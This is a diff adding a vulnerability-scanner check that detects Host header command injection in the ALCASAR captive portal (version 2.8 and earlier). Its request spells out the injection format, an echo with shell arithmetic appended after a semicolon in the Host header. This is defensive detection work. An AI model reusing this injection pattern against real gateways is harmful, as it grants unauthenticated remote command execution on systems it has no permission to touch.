@@ -1,0 +1,95 @@
+# ALCASAR <= 2.8 — command injection through the HTTP Host header of index.php (2014)
+#
+# The captive-portal gateway ALCASAR passes the HTTP Host header into a shell command line when it
+# builds a "mailto:" link on its landing page; text after a ";" in the header is executed and the
+# command output is part of the reply. No CVE is assigned.
+#
+# Detection (QoD 97, confirmed command execution): index.php (root and /alcasar) must carry the
+# "<title>ALCASAR" marker; then GET index.php is sent with
+#   Host: <target>mailto:<random>@<random>.org;echo NOCTIS<random>$((<a>+<b>));#
+# and the reply must contain NOCTIS<random><a+b>, which only a shell evaluating the header can
+# produce. A page that merely reflects the Host value shows the unexpanded $((a+b)) text, never the
+# sum. Nothing is written on the target.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_alcasar_rce_09_14.nasl (GPL-2.0-only), which runs "id".
+# Improvements over the NVT: a per-run computed marker instead of the generic uid= regex, the Host
+# header line is terminated properly (the NVT runs it into the Connection header) and the request
+# is sent verbatim with HTTP/1.1 and Connection: close.
+uid: 7ce28ac9-5f4f-45fe-ab22-9af34218be94
+name: "ALCASAR index.php Host header command injection"
+description: |
+  Detects the command injection in the Host header handling of the ALCASAR captive portal (version
+  2.8 and earlier).
+
+  The test first checks that index.php carries the ALCASAR page title (at the web root and under
+  /alcasar). It then requests the page with a Host header that has a shell command appended after a
+  semicolon: an echo of a random marker with a shell arithmetic expansion of two random numbers. The
+  vulnerability is reported when the reply contains the marker followed by the computed sum, which
+  only a shell evaluating the header can produce. Nothing is written on the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [alcasar, captive-portal, command-injection, rce, host-header, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# References: OpenVAS/Greenbone NASL 2014/gb_alcasar_rce_09_14.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(100000, 900000);
+      let b = rand_int(100000, 900000);
+      let marker = "NOCTIS" + rand_hex(4);
+      #{ cmd: "echo " + marker + "$((" + a.to_string() + "+" + b.to_string() + "))",
+         token: marker + (a + b).to_string(),
+         mail: "mailto:" + rand_hex(4) + "@" + rand_hex(4) + ".org" }
+    store_as: q
+
+  - id: init-landing
+    action: set_var
+    var_name: landing
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/alcasar"]
+      var: adir
+
+  - id: init-rce
+    action: set_var
+    var_name: rce
+    var_value: {connected: false, banner: ""}
+
+  - id: landing
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: landing
+
+  - id: inject
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'landing.status == 200 && type_of(landing.body) == "string" && stridx(landing.body, "<title>ALCASAR") >= 0'
+    send: "GET {{adir}}/index.php HTTP/1.1\r\nHost: {{target_host}}{{q.mail}};{{q.cmd}};#\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: rce
+
+  - id: report
+    action: match
+    source: rce.banner
+    pattern: "NOCTIS[0-9a-f]{8}[0-9]{6,7}"
+    condition: 'rce.connected == true && type_of(rce.banner) == "string" && stridx(rce.banner, q.token) >= 0'
+    on_match:
+      finding:
+        title: "ALCASAR index.php Host header command injection"
+        description: "The ALCASAR landing page ran a command appended to the HTTP Host header: an echo of a random marker with a shell arithmetic expansion of two random numbers came back with their sum, so an attacker can run arbitrary commands on the gateway without authentication."
+        remediation: "Upgrade ALCASAR to a release newer than 2.8, restrict the portal's management interface to trusted networks and review the gateway for compromise."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "index.php under '{{adir}}' answered the Host header command '{{q.cmd}}' with the computed token {{q.token}}"
+      stop: true
